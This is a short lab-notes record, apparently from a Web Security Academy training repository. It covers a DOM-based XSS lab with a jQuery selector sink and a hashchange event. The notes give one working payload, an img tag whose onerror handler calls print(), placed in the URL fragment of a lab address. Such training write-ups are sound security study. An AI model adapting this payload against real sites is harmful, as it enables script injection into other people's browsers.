@@ -1,0 +1,25 @@
+id: wsa/xss/lab-06/notes.txt
+title: Notes
+category: Payloads
+tool: null
+vuln_class: Xss
+tags:
+- wsa
+- xss
+source_repo: Web-Security-Academy-Series
+source_path: xss/lab-06/notes.txt
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/xss/lab-06/notes.txt
+source_license: GPL-3.0-or-later
+upstream_hash: f38e1577537b6260df972e454feb69dfa4de619a9c6b34f65908bdbe2a7801b9
+ingest_hash: f399b471a69c1dfa9b077db0a45c152da99fd2a247cedd44102cf50f7dec9174
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: |-
+  Lab #6 – DOM XSS in jQuery selector sink using a hashchange event
+
+  Target Goal - Exploit the DOM-based XSS vulnerability to call the print() function.
+
+  Analysis:
+
+  https://0a6e00b7036df1f6c1a449050018007a.web-security-academy.net/#%3Cimg%20src=1%20onerror=print()%3E
